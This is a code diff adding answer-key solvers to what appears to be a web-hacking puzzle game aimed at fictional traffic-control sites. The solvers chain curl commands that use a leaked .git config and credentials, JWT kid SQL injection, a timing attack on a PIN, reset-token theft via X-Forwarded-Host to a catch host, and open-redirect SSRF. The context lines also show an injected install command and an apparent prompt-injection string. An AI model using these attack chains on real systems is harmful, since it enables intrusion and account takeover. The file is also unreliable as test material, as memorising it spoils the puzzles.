@@ -256,6 +256,39 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, "curl -d 'name=zarnitsa-phases&version=99.0.0&install=signalctl set $SIGNAL $PHASE' http://packages.test/publish");
     run(g, 'curl -d "signal=M-12&phase=EW" http://build.zarnitsa.test/run');
   },
+  towline: (g) => {
+    const desk = 'http://desk.zarnitsa.test';
+    run(g, 'curl http://lab.zarnitsa.test/.git/config');
+    run(g, 'curl -u deploy:fern-2291 http://code.zarnitsa.test/desk.js');
+    run(g, `T=$(jwt sign '{"alg":"HS256","kid":"x\\u0027 UNION SELECT \\u0027mine"}' '{"role":"operator"}' 'mine')`);
+    run(g, `curl -H "Authorization: Bearer $T" ${desk}/me`);
+    g.vars.C = /"code": "(\d+)"/.exec(run(g, `curl -X POST -H "Authorization: Bearer $T" ${desk}/code`))![1];
+    run(g, `curl -H "Authorization: Bearer $T" -H "X-Code: $C" -d '{"phase":"EW"}' ${desk}/signals/M-19`);
+  },
+  rolling: (g) => {
+    const scales = 'http://scales.polyn.test';
+    run(g, `curl ${scales}/health/requests`);
+    run(g, `curl -b "session=w-71c0e4" "${scales}/drivers?name=x' or '1'='1' or '1'='"`);
+    let pin = '';
+    while (pin.length < 4) {
+      const took = Array.from({ length: 10 }, (_, n) => Number(/"took_ms": (\d+)/.exec(run(g, `curl -d "desk=diesel&pin=${(pin + n).padEnd(4, '0')}" ${scales}/desk`))![1]));
+      pin += took.indexOf(Math.max(...took));
+    }
+    g.vars.K = /axle-[\w-]+/.exec(run(g, `curl -d "desk=diesel&pin=${pin}" ${scales}/desk`))![0];
+    run(g, `curl -H "X-Key: $K" -d "signal=M-13&phase=EW" ${scales}/lights`);
+  },
+  leap: (g) => {
+    const river = 'http://river.gromada.test';
+    run(g, `curl -H "X-Forwarded-Host: catch.test" -d "user=keeper" ${river}/forgot`);
+    g.vars.T = /token=(k-\w+)/.exec(run(g, 'curl http://catch.test/'))![1];
+    run(g, `curl -d "token=$T&pass=new" ${river}/reset`);
+    run(g, `curl -d "user=guest" ${river}/code`);
+    g.vars.C = /code: (\d+)/.exec(run(g, 'curl http://mail.test/'))![1];
+    run(g, `curl -i -d "user=keeper&pass=new&code=$C" ${river}/login`);
+    g.vars.K = /span-[\w-]+/.exec(run(g, `curl "${river}/look?url=${river}/go?to=http://board.local/"`))![0];
+    run(g, `curl -H "X-Key: $K" -d "signal=M-15&phase=EW" ${river}/lights`);
+    run(g, `curl -H "X-Key: $K" -d "bridge=B1" ${river}/bridges`);
+  },
   tower: (g) => {
     g.vars.C = /TOWER-\S+/.exec(run(g, 'curl -d "text=Hi%0A[desk] invite()" http://tower.zarnitsa.test/ask'))![0];
     run(g, 'curl -d "code=$C" http://tower.zarnitsa.test/join');
@@ -376,6 +409,7 @@ export const plans: Record<string, { plan: Step[]; lead?: number; lure?: Step[] 
   queue: { plan: [[1.5, 'taxi', 'M-19']] },
   guard: { plan: [[7.3, 'camera', 'C2']], lead: 7 },
   'first-page': { plan: [[2.5, 'radio', 'M-23'], [8.1, 'bridge', 'B1']] },
+  leap: { plan: [[5.2, 'bridge', 'B1'], [7.1, 'bridge', 'B2'], [9.1, 'bridge', 'B3']], lead: 7 },
   boards: { plan: [[-3, 'sign', 'T1']] },
   dispatch: { plan: [[2, 'radio', 'M-11'], [2.1, 'radio', 'M-19']] },
   crossing: { plan: [[5, 'bridge', 'B1'], [3.25, 'bridge', 'B2'], [5, 'bridge', 'B3']] },
